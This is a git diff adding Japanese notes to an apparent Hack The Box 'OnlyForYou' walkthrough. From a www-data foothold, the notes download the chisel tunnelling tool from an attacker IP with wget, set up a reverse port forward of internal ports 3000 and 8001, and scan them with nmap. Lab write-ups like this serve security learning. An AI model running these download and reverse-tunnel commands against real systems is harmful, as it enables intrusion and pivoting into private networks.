@@ -345,6 +345,8 @@ _=/usr/bin/env
 
 #netstat でリッスン中のポートを調べる。
 
+	3000, 8001 ポートがあやしい。
+	
 ```
 www-data@only4you:~$ netstat -ntlp   
 netstat -ntlp
@@ -365,8 +367,44 @@ www-data@only4you:~$
 ```
 
 
+victim側にchiselをダウンロードさせる。
+（--limit-rateを制限をかけないと、途中で止まってします。）
+```
+$ wget --limit-rate=1k --tries=3 http://10.10.14.16:8000/chisel.zip
 
+```
 
+chiselで3000, 8001をローカルにポートフォワードする。
+
+```local
+$ chisel server --reverse --port 8000
+```
+
+```server
+# chmod +x ./chisel
+# ./chisel client 10.10.14.16:8000 R:3000:172.17.0.1:3000 R:8001:172.17.0.1:8001
+```
+
+localhostに向けてnmapをする。
+
+```
+┌──(kali㉿kali)-[~/htb/onlyforyou]
+└─$ nmap -sV -sC -Pn -p 3000,8001 --min-rate 5000 -oN nmap.txt localhost   
+Starting Nmap 7.94 ( https://nmap.org ) at 2023-08-15 09:42 EDT
+Stats: 0:01:18 elapsed; 0 hosts completed (1 up), 1 undergoing Service Scan
+Service scan Timing: About 0.00% done
+Stats: 0:01:23 elapsed; 0 hosts completed (1 up), 1 undergoing Service Scan
+Service scan Timing: About 0.00% done
+Stats: 0:02:06 elapsed; 0 hosts completed (1 up), 1 undergoing Service Scan
+Service scan Timing: About 0.00% done
+Nmap scan report for localhost (127.0.0.1)
+Host is up (0.0088s latency).
+Other addresses for localhost (not scanned): ::1
+
+PORT     STATE SERVICE      VERSION
+3000/tcp open  ppp?
+8001/tcp open  vcom-tunnel?
+```
 
 
 
